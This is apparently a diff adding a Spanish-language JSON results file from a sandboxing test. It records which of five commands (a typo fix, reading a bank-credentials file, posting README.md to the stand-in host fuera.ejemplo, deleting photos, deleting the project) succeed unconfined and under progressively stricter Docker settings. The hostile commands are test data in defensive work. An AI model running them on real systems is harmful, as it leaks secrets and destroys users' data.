@@ -1,0 +1,110 @@
+{
+ "docker": "29.10.2",
+ "casos": {
+  "suelto/arregla": {
+   "orden": "sed -i s/Acadmia/Academia/ web.py",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "suelto/lee": {
+   "orden": "cat ~/claves/banco.txt",
+   "sale": "azul-42-inventada",
+   "consigue": true
+  },
+  "suelto/manda": {
+   "orden": "wget -T 3 -qO- --post-file=README.md http://fuera.ejemplo:8092",
+   "sale": "recibido",
+   "consigue": true
+  },
+  "suelto/fotos": {
+   "orden": "rm -r ~/fotos",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "suelto/proyecto": {
+   "orden": "rm -r web.py README.md",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "todo/arregla": {
+   "orden": "docker run --rm -v ~:/home/yo -w /home/yo/proyecto --user 1000:1000 alpine\n  sed -i s/Acadmia/Academia/ web.py",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "todo/lee": {
+   "orden": "docker run --rm -v ~:/home/yo -w /home/yo/proyecto --user 1000:1000 alpine\n  cat /home/yo/claves/banco.txt",
+   "sale": "azul-42-inventada",
+   "consigue": true
+  },
+  "todo/manda": {
+   "orden": "docker run --rm -v ~:/home/yo -w /home/yo/proyecto --user 1000:1000 alpine\n  wget -T 3 -qO- --post-file=README.md http://fuera.ejemplo:8092",
+   "sale": "recibido",
+   "consigue": true
+  },
+  "todo/fotos": {
+   "orden": "docker run --rm -v ~:/home/yo -w /home/yo/proyecto --user 1000:1000 alpine\n  rm -r /home/yo/fotos",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "todo/proyecto": {
+   "orden": "docker run --rm -v ~:/home/yo -w /home/yo/proyecto --user 1000:1000 alpine\n  rm -r web.py README.md",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "proyecto/arregla": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 alpine\n  sed -i s/Acadmia/Academia/ web.py",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "proyecto/lee": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 alpine\n  cat ~/claves/banco.txt",
+   "sale": "cat: can't open '/home/yo/claves/banco.txt': No such file or directory",
+   "consigue": false
+  },
+  "proyecto/manda": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 alpine\n  wget -T 3 -qO- --post-file=README.md http://fuera.ejemplo:8092",
+   "sale": "recibido",
+   "consigue": true
+  },
+  "proyecto/fotos": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 alpine\n  rm -r ~/fotos",
+   "sale": "rm: can't remove '/home/yo/fotos': No such file or directory",
+   "consigue": false
+  },
+  "proyecto/proyecto": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 alpine\n  rm -r web.py README.md",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "cerrado/arregla": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 --cap-drop ALL --read-only --tmpfs /tmp --network none -m 512m alpine\n  sed -i s/Acadmia/Academia/ web.py",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  },
+  "cerrado/lee": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 --cap-drop ALL --read-only --tmpfs /tmp --network none -m 512m alpine\n  cat ~/claves/banco.txt",
+   "sale": "cat: can't open '/home/yo/claves/banco.txt': No such file or directory",
+   "consigue": false
+  },
+  "cerrado/manda": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 --cap-drop ALL --read-only --tmpfs /tmp --network none -m 512m alpine\n  wget -T 3 -qO- --post-file=README.md http://fuera.ejemplo:8092",
+   "sale": "wget: can't connect to remote host (fuera.ejemplo): Network unreachable",
+   "consigue": false
+  },
+  "cerrado/fotos": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 --cap-drop ALL --read-only --tmpfs /tmp --network none -m 512m alpine\n  rm -r ~/fotos",
+   "sale": "rm: can't remove '/home/yo/fotos': No such file or directory",
+   "consigue": false
+  },
+  "cerrado/proyecto": {
+   "orden": "docker run --rm -v ./:/trabajo -w /trabajo --user 1000:1000 --cap-drop ALL --read-only --tmpfs /tmp --network none -m 512m alpine\n  rm -r web.py README.md",
+   "sale": "(sin decir nada)",
+   "consigue": true
+  }
+ },
+ "portero": {
+  "modelo": "soy el modelo",
+  "otro": "wget: can't connect to remote host (172.17.0.1): Network unreachable",
+  "internet": "wget: bad address 'example.com'"
+ }
+}
